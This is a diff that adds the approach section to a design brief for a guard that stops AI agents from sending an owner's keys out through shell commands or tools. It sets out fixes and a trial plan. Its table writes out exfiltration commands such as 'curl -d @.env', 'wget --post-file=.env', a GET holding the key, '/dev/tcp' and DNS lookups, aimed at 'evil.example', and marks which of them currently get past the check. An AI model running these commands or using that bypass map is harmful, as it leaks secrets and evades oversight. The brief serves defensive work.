@@ -61,7 +61,75 @@ An Agent (or text it read on a page) wants a key or a file of the Owner's to lea
 
 ## Approach
 
-(The worker writes this.)
+Judged on `main` `112b3651b6` (VERSION 183) through the add-on's own `pre_tool_call` (the `Engine` and `World` of `test_guard_hooks.py`), never run. The probe was outside the repository, on Linux, so Low was not tried. Nobody watches in the probe, so a card comes back as a refusal: "asks" means that.
+
+### 1. What judges a send today
+
+- **Gates:** `guard.py:1593` (`actions.cannot_read`), `guard.py:1604` (`outside.classify`).
+- **`outside.py:380` `_terminal`** walks each command (through `handed.read`, to depth 3) into three rules: `:251`/`:273` `_web` (curl, wget, Invoke-WebRequest, httpie; a send only with a sending method or data, never a GET); `:314` `_other`, a list (git push, gh, nc, ssh, ftp, aws s3, rclone, publishers, scp, rsync, sftp, mailers); `:384`, a line `handed` cannot read (`handed.py:471` `_CODE_RUNNERS` one-liners, encoded, in a variable) asks.
+- **`handed.py:1100` `_program_file`:** a script in the folder runs unasked, its text unread.
+- **`low.py:854`/`:913`:** a Low restricted token: writes and the data folder, nothing about the network.
+- **Engine tools** by name (`outside.py:515`): `web_extract`, `browser_navigate`, `web_search` are not sends.
+
+| Road (made-up key in `.env`, host `evil.example`) | Verdict |
+|---|---|
+| The known issue's eleven: `/dev/tcp`, `/dev/udp`, `telnet`, `socat`, `openssl s_client`, `bitsadmin /upload`, `certutil -urlcache`, `wget URL`, `git fetch URL` | **goes** (9) |
+| `wsl curl -d @.env URL`, `busybox wget --post-file=.env URL` | asks (read through the wrapper); their GET forms go |
+| The listed ten: `curl -d`, `ssh`, `nc`, `scp`, `rsync`, `ftp`, `git push` | asks (send card) |
+| The listed ten: `python -c`, `node -e`, `powershell -c` | asks ("cannot read" card) |
+| A GET carrying the key: `curl "URL?k=$(cat .env)"` outside a Workspace; also `Invoke-WebRequest` GET, `git clone URL`, `nslookup`/`ping <key>.host`, `explorer URL` | **goes** |
+| A program written a moment ago, then run: `python send.py`, `node send.js`, `ruby send.rb`, `./tool.exe` | **goes** |
+| Written and run on the same line; `bash send.sh` holding `curl -d` | asks |
+| `npm install pkg` (runs the package's own scripts) | **goes** |
+| Engine tools with the key in a URL or a query: `web_extract`, `browser_navigate`, `web_search` | **goes** |
+
+Every road that goes is a program missing from the list or one that runs code the reader does not read. No list can name "any program the Agent writes".
+
+### 2. Options
+
+Baseline: the 75 ordinary lines are `ORDINARY_343`, on 343's branch (`aa9083bf11`), not on `main`. At `main`'s hook, in a Workspace with no instruction file, **19 ask today**.
+
+**(a) A longer list.** Add the eleven, a GET that carries a substitution, `explorer URL` and name lookups to `outside.py`.
+- **Stops:** those roads, written the ordinary way.
+- **Does not stop:** a script written in the folder, a copied or renamed program, a language's own calls, the next unlisted program (gawk's `/inet` files, `Start-BitsTransfer`, `msiexec URL`).
+- **Sees:** 0 new cards on the 75. **Cost:** small. **If wrong:** a key leaves by program twelve, unseen; the 24th wave of spellings the ledger rejected (25 and 27 November).
+
+**(b) The reverse rule.** A line asks unless every program in it is on a short list: shell builtins, about 30 file programs, and git's local verbs.
+- **Stops:** every unlisted program, including copied and renamed ones.
+- **Does not stop:** what a listed program does itself: bash's own `/dev/tcp` (bash is on every line), awk's `/inet` files, git's hooks and settings, sed's `e`. With `python`, `node`, `npm`, `make` on the list a script the Agent wrote sends; off it, ordinary building asks.
+- **Sees:** 16 of the 75 run a program off the list, 8 of them new cards: **27 of 75 ask (36 %)** (`npm run dev`, `npm run build`, `node -v`, `python scripts/build.py`, `make test`, `docker run`, `code`, `awk`). The shape rejected on 26 November (67 of 190).
+- **Cost:** medium. **If wrong:** a person stops reading cards.
+
+**(c) A layer below the command line: the launcher starts the command with no network.**
+- **What Windows offers:** Low blocks writing up, not the network; nor does a restricted token. The one per-process network wall without administrator rights is an **AppContainer**: a process in one with no network capability, and its children, open no connection, enforced by the system. Started with ctypes like `low.py` today: no dependency.
+- **Stops (if the trials hold):** every program and spelling, a script written a moment ago and `/dev/tcp` included: the socket is refused, not the word.
+- **Does not stop:** work handed to a process outside the box (the transfer service behind `bitsadmin`, the name resolver behind `ping`, the Linux subsystem behind `wsl`, printing, the browser opened by the shell: each to be tried); the engine's own tools; a Workspace in a folder a sync program uploads; a yes.
+- **Sees:** one card, "{Agent} wants this command to reach the internet: {host}"; a yes starts that one command with the network. Without a yes, 3 of the 75 fail (`npx` fetching, `docker`'s image, `npm run dev` served to the preview: AppContainers are cut off from loopback, and the exemption needs administrator rights); 8 of the 53 in `test_guard_actions.py::_ORDINARY` (five curl reads, `npm install`, a local server). A box reads only what is granted (each Workspace, the Git copy, the tools store, the Low home, like `low.label_low`): **9 of the 75 read the person's home** (`~/.ssh`, `~/.gitconfig`, Documents) and would fail: safer for keys, the Owner's decision.
+- **Cost:** large: a second start in `low.py`, grants, the yes carried to the launcher, Windows-only tests. **If wrong:** a road the trials missed leaks, no worse than today; a box that breaks Git's bash, Python or Node stops work, and one file turns it off like `low.OFF_FILE`.
+
+**(d) Administrator rights at install (the Owner's decision).** Agents' commands run as a second Windows user with a firewall rule for it. Stops what (c) stops with fewer lost reads; costs an elevated install, an extra account, an undo that needs administrator rights. No money. Not for the beta.
+
+### 3. Recommendation
+
+**(c), with the reading kept as the net that words the card.** `low.py` owns "may this command reach the network" (it already starts every key Agent's command, in one place); `outside.py` keeps only what the card says a line sends. A new program needs no code: unknown fails closed.
+
+**Not buildable yet: it depends on Windows (the stop condition).** First a trial, local on the Owner's Windows 11 computer, a builder at Opus high, no product code: a scratch launcher starts programs in a box with no capability. Nothing reaches anyone: "refused" is a connect to `192.0.2.1` (documentation-only, never routed) failing at once rather than timing out, and to a Medium listener on `127.0.0.1`.
+
+0. **Trial.** T1: Git's bash, Python, Node, git run in a granted folder; the 75's local lines succeed. T2: both connects refused from `/dev/tcp`, Python, Node, curl, also with the firewall off. T3: which brokered roads are refused (`bitsadmin`, `certutil`, a name lookup, `explorer`/`start` URL, `wsl`). T4: a dev server in the box reached from the preview or not. T5: with the capability, `npm install` works.
+1. `low.py` starts key Agents' commands in the box, grants beside `label_low`. **Check:** on Windows, `192.0.2.1` refused from four programs; the 75's local lines run.
+2. A card's yes (send or cannot-read) starts that one command with the network. **Check:** a hook test: approved launch carries the capability, unapproved does not.
+3. A refused connection tells the Agent to ask. **Check:** the launcher's output.
+4. `outside.py`'s list stops growing. **Check:** known issues marks the eleven "fails closed".
+
+If T1 or T2 fails, Windows offers no wall without administrator rights: (a) closes the eleven, written as debt, and the Owner decides (d).
+
+### 4. What stays open, whatever is chosen
+
+- The engine's own tools put anything in a URL or a search with no card (`web_extract`, `browser_navigate`, `web_search`); they run in the engine, not the launcher. Owner: `outside.classify`, a brief of its own.
+- Whatever an Agent reads goes to its model's provider in the conversation: how an Agent works, not a road through a command.
+- A Workspace in a folder a sync program uploads.
+- A yes to a fetch: an install runs the package's code with the network.
+- With Low off, off Windows, and for Agents on a plan (their program's own box), there is no wall: the list is all there is.
 
 ## Report
 
